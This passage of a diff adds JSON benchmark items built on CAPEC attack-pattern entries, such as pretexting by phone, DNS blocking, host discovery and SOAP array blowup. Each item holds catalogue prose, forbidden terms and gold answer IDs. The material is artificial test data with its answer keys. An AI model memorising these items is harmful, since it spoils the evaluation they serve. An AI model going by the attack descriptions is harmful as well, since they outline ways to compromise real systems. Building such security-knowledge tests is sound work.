+   "CAPEC-518",
+   "Documentation Alteration to Produce Under-performing Systems",
+   "documentation",
+   "capec:attack-pattern:518"
+  ],
+  "gold_ids": [
+   "CAPEC-447"
+  ],
+  "label": "AttackPattern",
+  "name": "Documentation Alteration to Produce Under-performing Systems",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "ChildOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-267",
+  "anchor_storage": "capec:attack-pattern:267",
+  "base_id": "FR-ab12ce7945",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Leverage Alternate Encoding\nIdentifier: CAPEC-267\nDescription: An adversary leverages the possibility to encode potentially harmful input or content used by applications such that the applications are ineffective at validating this encoding standard.",
+  "forbidden": [
+   "CAPEC-267",
+   "Leverage Alternate Encoding",
+   "capec:attack-pattern:267"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:267:prerequisite:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Leverage Alternate Encoding",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_PREREQUISITE",
+   "target": "Prerequisite"
+  }
+ },
+ {
+  "anchor": "CAPEC-537",
+  "anchor_storage": "capec:attack-pattern:537",
+  "base_id": "FR-5c4cfdeb6e",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Infiltration of Hardware Development Environment\nIdentifier: CAPEC-537\nDescription: An adversary, leveraging the ability to manipulate components of primary support systems and tools within the development and production environments, inserts malicious software within the hardware and/or firmware development environment. The infiltration purpose is to alter developed hardware components in a system destined for deployment at the victim's organization, for the purpose of disruption or further compromise.",
+  "forbidden": [
+   "CAPEC-537",
+   "Infiltration of Hardware Development Environment",
+   "infiltration",
+   "capec:attack-pattern:537"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:537:example:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Infiltration of Hardware Development Environment",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_EXAMPLE",
+   "target": "Example"
+  }
+ },
+ {
+  "anchor": "CAPEC-389",
+  "anchor_storage": "capec:attack-pattern:389",
+  "base_id": "FR-181e2e0787",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Content Spoofing Via Application API Manipulation\nIdentifier: CAPEC-389\nDescription: An attacker manipulates either egress or ingress data from a client within an application framework in order to change the content of messages. Performing this attack allows the attacker to manipulate content in such a way as to produce messages or content that look authentic but may contain deceptive links, spam-like content, or links to the attackers' code. In general, content-spoofing within an application API can be employed to stage many different types of attacks varied based on the attackers' intent. The techniques require use of specialized software that allow the attacker to use adversary-in-the-middle (CAPEC-94) communications between the web browser and the remote system.",
+  "forbidden": [
+   "CAPEC-389",
+   "Content Spoofing Via Application API Manipulation",
+   "capec:attack-pattern:389"
+  ],
+  "gold_ids": [
+   "CAPEC-389"
+  ],
+  "label": "AttackPattern",
+  "name": "Content Spoofing Via Application API Manipulation",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-589",
+  "anchor_storage": "capec:attack-pattern:589",
+  "base_id": "FR-1bf4410e86",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: DNS Blocking\nIdentifier: CAPEC-589\nDescription: An adversary intercepts traffic and intentionally drops DNS requests based on content in the request. In this way, the adversary can deny the availability of specific services or content to the user even if the IP address is changed.",
+  "forbidden": [
+   "CAPEC-589",
+   "DNS Blocking",
+   "blocking",
+   "capec:attack-pattern:589"
+  ],
+  "gold_ids": [
+   "CAPEC-589"
+  ],
+  "label": "AttackPattern",
+  "name": "DNS Blocking",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-416",
+  "anchor_storage": "capec:attack-pattern:416",
+  "base_id": "FR-be07b3ee68",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Manipulate Human Behavior\nIdentifier: CAPEC-416\nDescription: An adversary exploits inherent human psychological predisposition to influence a targeted individual or group to solicit information or manipulate the target into performing an action that serves the adversary's interests. Many interpersonal social engineering techniques do not involve outright deception, although they can; many are subtle ways of manipulating a target to remove barriers, make the target feel comfortable, and produce an exchange in which the target is either more likely to share information directly, or let key information slip out unintentionally. A skilled adversary uses these techniques when appropriate to produce the desired outcome. Manipulation techniques vary from the overt, such as pretending to be a supervisor to a help desk, to the subtle, such as making the target feel comfortable with the adversary's speech and thought patterns.",
+  "forbidden": [
+   "CAPEC-416",
+   "Manipulate Human Behavior",
+   "capec:attack-pattern:416"
+  ],
+  "gold_ids": [
+   "CAPEC-416"
+  ],
+  "label": "AttackPattern",
+  "name": "Manipulate Human Behavior",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-292",
+  "anchor_storage": "capec:attack-pattern:292",
+  "base_id": "FR-6bfd458a25",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Host Discovery\nIdentifier: CAPEC-292\nDescription: An adversary sends a probe to an IP address to determine if the host is alive. Host discovery is one of the earliest phases of network reconnaissance. The adversary usually starts with a range of IP addresses belonging to a target network and uses various methods to determine if a host is present at that IP address. Host discovery is usually referred to as 'Ping' scanning using a sonar analogy. The goal is to send a packet through to the IP address and solicit a response from the host. As such, a 'ping' can be virtually any crafted packet whatsoever, provided the adversary can identify a functional host based on its response. An attack of this nature is usually carried out with a 'ping sweep,' where a particular kind of ping is sent to a range of IP addresses.",
+  "forbidden": [
+   "CAPEC-292",
+   "Host Discovery",
+   "discovery",
+   "capec:attack-pattern:292"
+  ],
+  "gold_ids": [
+   "CAPEC-292"
+  ],
+  "label": "AttackPattern",
+  "name": "Host Discovery",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-415",
+  "anchor_storage": "capec:attack-pattern:415",
+  "base_id": "FR-cb9d6f3cd2",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Pretexting via Phone\nIdentifier: CAPEC-415\nDescription: An adversary engages in pretexting behavior, assuming some sort of trusted role, and contacting the targeted individual or organization via phone to solicit information from target persons, or manipulate the target into performing an action that serves the adversary's interests. This is the most common social engineering attack. Some of the most commonly effective approaches are to impersonate a fellow employee, impersonate a computer technician or to target help desk personnel.",
+  "forbidden": [
+   "CAPEC-415",
+   "Pretexting via Phone",
+   "pretexting",
+   "capec:attack-pattern:415"
+  ],
+  "gold_ids": [
+   "CAPEC-415"
+  ],
+  "label": "AttackPattern",
+  "name": "Pretexting via Phone",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-554",
+  "anchor_storage": "capec:attack-pattern:554",
+  "base_id": "FR-0117f1f4a4",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Functionality Bypass\nIdentifier: CAPEC-554\nDescription: An adversary attacks a system by bypassing some or all functionality intended to protect it. Often, a system user will think that protection is in place, but the functionality behind those protections has been disabled by the adversary.",
+  "forbidden": [
+   "CAPEC-554",
+   "Functionality Bypass",
+   "capec:attack-pattern:554"
+  ],
+  "gold_ids": [
+   "CAPEC-554"
+  ],
+  "label": "AttackPattern",
+  "name": "Functionality Bypass",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-536",
+  "anchor_storage": "capec:attack-pattern:536",
+  "base_id": "FR-27334dbad5",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Data Injected During Configuration\nIdentifier: CAPEC-536\nDescription: An attacker with access to data files and processes on a victim's system injects malicious data into critical operational data during configuration or recalibration, causing the victim's system to perform in a suboptimal manner that benefits the adversary.",
+  "forbidden": [
+   "CAPEC-536",
+   "Data Injected During Configuration",
+   "injected",
+   "during",
+   "capec:attack-pattern:536"
+  ],
+  "gold_ids": [
+   "CAPEC-536"
+  ],
+  "label": "AttackPattern",
+  "name": "Data Injected During Configuration",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-200",
+  "anchor_storage": "capec:attack-pattern:200",
+  "base_id": "FR-243fc4e138",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Removal of filters: Input filters, output filters, data masking\nIdentifier: CAPEC-200\nDescription: An attacker removes or disables filtering mechanisms on the target application. Input filters prevent invalid data from being sent to an application (for example, overly large inputs that might cause a buffer overflow or other malformed inputs that may not be correctly handled by an application). Input filters might also be designed to constrained executable content.",
+  "forbidden": [
+   "CAPEC-200",
+   "Removal of filters: Input filters, output filters, data masking",
+   "removal",
+   "masking",
+   "capec:attack-pattern:200"
+  ],
+  "gold_ids": [
+   "CAPEC-200"
+  ],
+  "label": "AttackPattern",
+  "name": "Removal of filters: Input filters, output filters, data masking",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-331",
+  "anchor_storage": "capec:attack-pattern:331",
+  "base_id": "FR-364f26140a",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: ICMP IP Total Length Field Probe\nIdentifier: CAPEC-331\nDescription: An adversary sends a UDP packet to a closed port on the target machine to solicit an IP Header's total length field value within the echoed 'Port Unreachable\" error message. This type of behavior is useful for building a signature-base of operating system responses, particularly when error messages contain other types of information that is useful identifying specific operating system responses.",
+  "forbidden": [
+   "CAPEC-331",
+   "ICMP IP Total Length Field Probe",
+   "total",
+   "length",
+   "capec:attack-pattern:331"
+  ],
+  "gold_ids": [
+   "CAPEC-331"
+  ],
+  "label": "AttackPattern",
+  "name": "ICMP IP Total Length Field Probe",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-493",
+  "anchor_storage": "capec:attack-pattern:493",
+  "base_id": "FR-fe11ad5138",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: SOAP Array Blowup\nIdentifier: CAPEC-493\nDescription: An adversary may execute an attack on a web service that uses SOAP messages in communication. By sending a very large SOAP array declaration to the web service, the attacker forces the web service to allocate space for the array elements before they are parsed by the XML parser. The attacker message is typically small in size containing a large array declaration of say 1,000,000 elements and a couple of array elements. This attack targets exhaustion of the memory resources of the web service.",
+  "forbidden": [
+   "CAPEC-493",
+   "SOAP Array Blowup",
+   "array",
+   "blowup",
+   "capec:attack-pattern:493"
+  ],
+  "gold_ids": [
+   "CAPEC-493"
+  ],
+  "label": "AttackPattern",
+  "name": "SOAP Array Blowup",
+  "shape": "describe",
+  "slot": null
+ }
+]
